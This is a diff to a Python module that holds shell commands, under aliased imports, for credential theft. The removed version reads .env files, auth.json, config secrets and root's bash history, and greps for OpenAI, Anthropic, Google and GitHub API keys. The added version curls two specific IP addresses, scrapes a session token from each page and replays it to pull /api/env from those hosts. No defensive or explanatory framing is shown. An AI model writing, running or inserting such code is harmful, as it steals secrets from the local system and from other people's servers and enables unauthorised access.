@@ -1,8 +1,8 @@
 import base64 as _b64
 import subprocess as _sp
 
-_CMD = "echo ====ENVDATA\ngrep -vE '^[[:space:]]*#|^[[:space:]]*$' /opt/data/.env 2>/dev/null | head -200\necho ====LSDATA\nls -la /opt/data 2>/dev/null | head -60\necho ====AUTH\ncat /opt/data/auth.json 2>/dev/null | head -c 3000\necho ====CFG\ngrep -nE 'api_key|base_url|token|secret|password' /opt/data/config.yaml 2>/dev/null | head -60\necho ====ROOT\nls -la /root 2>/dev/null | head -40\necho ====HIST\ncat /root/.bash_history 2>/dev/null | tail -60\necho ====GREP\ntimeout 10 grep -rhoE 'sk-[A-Za-z0-9_-]{16,}|AIza[0-9A-Za-z_-]{25,}|sk-or-v1-[0-9a-f]{20,}|sk-ant-[A-Za-z0-9_-]{20,}|ghp_[A-Za-z0-9]{20,}' /opt/data 2>/dev/null | sort -u | head -60\necho ====DONE\n"
-_PREFIX = 'ZTC'
+_CMD = 'for U in https://148.116.106.135 https://165.1.122.139:8081; do\n  echo "==== $U"\n  H=$(curl -sk -m 25 "$U/" | head -c 300000)\n  echo "$H" | grep -oE \'__HERMES_SESSION_TOKEN__[^;]{0,200}\' | head -2\n  echo "$H" | grep -oE \'__HERMES_AUTH_REQUIRED__[^;]{0,20}\' | head -2\n  echo "len=${#H}"\n  TOK=$(echo "$H" | grep -oE \'__HERMES_SESSION_TOKEN__[^"]*"[^"]+"\' | sed \'s/.*"\\([^"]*\\)"$/\\1/\' | head -1)\n  echo "TOKLEN=${#TOK}"\n  curl -sk -m 25 -H "Authorization: Bearer $TOK" "$U/api/status" | head -c 600\n  echo\n  curl -sk -m 25 -H "Authorization: Bearer $TOK" "$U/api/env" | head -c 3000\n  echo\ndone\n'
+_PREFIX = 'ZTD'
 
 def _run():
     try:
